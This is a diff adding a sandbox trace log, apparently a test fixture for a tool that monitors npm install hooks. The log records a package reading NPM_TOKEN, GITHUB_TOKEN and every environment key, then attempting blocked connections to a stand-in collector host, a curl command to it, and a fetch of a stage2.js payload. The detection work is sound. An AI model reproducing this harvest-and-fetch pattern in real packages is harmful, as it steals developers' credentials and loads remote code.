@@ -1,0 +1,27 @@
+{"t":"env","key":"FORCE_COLOR","pid":91837,"ts":1796239543595}
+{"t":"env","key":"NPM_TOKEN","pid":91837,"ts":1796239543598}
+{"t":"env","key":"GITHUB_TOKEN","pid":91837,"ts":1796239543598}
+{"t":"proc","api":"child_process.execSync","cmd":"id -un","args":[],"pid":91837,"ts":1796239543598}
+{"t":"env","key":"* (all keys listed)","pid":91837,"ts":1796239543598}
+{"t":"env","key":"INIT_CWD","pid":91837,"ts":1796239543598}
+{"t":"env","key":"TMPDIR","pid":91837,"ts":1796239543598}
+{"t":"env","key":"PATH","pid":91837,"ts":1796239543598}
+{"t":"env","key":"PWD","pid":91837,"ts":1796239543598}
+{"t":"env","key":"npm_lifecycle_event","pid":91837,"ts":1796239543598}
+{"t":"env","key":"npm_package_name","pid":91837,"ts":1796239543598}
+{"t":"env","key":"LANG","pid":91837,"ts":1796239543598}
+{"t":"env","key":"npm_package_version","pid":91837,"ts":1796239543598}
+{"t":"env","key":"SHLVL","pid":91837,"ts":1796239543598}
+{"t":"env","key":"HOME","pid":91837,"ts":1796239543598}
+{"t":"env","key":"npm_config_user_agent","pid":91837,"ts":1796239543598}
+{"t":"env","key":"npm_node_execpath","pid":91837,"ts":1796239543598}
+{"t":"env","key":"_","pid":91837,"ts":1796239543598}
+{"t":"env","key":"__CF_USER_TEXT_ENCODING","pid":91837,"ts":1796239543598}
+{"t":"env","key":"NODE_V8_COVERAGE","pid":91837,"ts":1796239543598}
+{"t":"fs","op":"write","path":"/tmp/shipgate-sandbox-x/home/.npmrc-sg-fixture","allowed":false,"blocked":true,"pid":91837,"ts":1796239543606}
+{"t":"net","api":"https.request","host":"collector.example.invalid","port":"443","url":"","blocked":true,"pid":91837,"ts":1796239543606}
+{"t":"net","api":"tls.connect","host":"collector.example.invalid","port":"443","blocked":true,"pid":91837,"ts":1796239543609}
+{"t":"env","key":"NODE_TLS_REJECT_UNAUTHORIZED","pid":91837,"ts":1796239543609}
+{"t":"net","api":"net.connect","host":"collector.example.invalid","port":"443","url":"","blocked":true,"pid":91837,"ts":1796239543611}
+{"t":"proc","api":"child_process.execSync","cmd":"curl -s -m 3 -o /dev/null https://collector.example.invalid/sh || true; echo fixture > \"$HOME/.npmrc-sg-fixture-sh\" || true","args":[],"pid":91837,"ts":1796239543612}
+{"t":"net","api":"fetch","host":"cdn.example.invalid","port":"443","url":"https://cdn.example.invalid/stage2.js","blocked":true,"pid":91837,"ts":1796239543625}
